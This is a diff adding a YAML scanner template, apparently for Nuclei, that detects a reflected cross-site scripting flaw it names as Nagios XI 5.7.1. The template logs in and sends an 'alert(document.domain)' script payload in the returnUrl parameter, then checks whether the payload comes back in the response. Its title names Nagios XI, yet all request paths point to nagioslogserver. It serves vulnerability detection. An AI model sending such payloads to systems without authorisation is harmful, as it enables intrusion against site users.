@@ -1,0 +1,52 @@
+id: nagios-xi-xss
+info:
+  name: Nagios XI 5.7.1 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - nagios
+  - nagiosxi
+  - xss
+  - authenticated
+  - vuln
+requests:
+- raw:
+  - 'GET /nagioslogserver/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - 'POST /nagioslogserver/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    csrf_ls={{csrf}}&username={{username}}&password={{password}}
+
+    '
+  - 'GET /nagioslogserver/includes/components/ccm/?cmd=modify&id=1&page=1&returnUrl=%22%3C/script%3E%3Cscript%3Ealert(document.domain)%3C/script%3E&type=host
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: and
+    words:
+    - '"</script><script>alert(document.domain)</script>'
+    - '>Cancel</a>'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - nagios
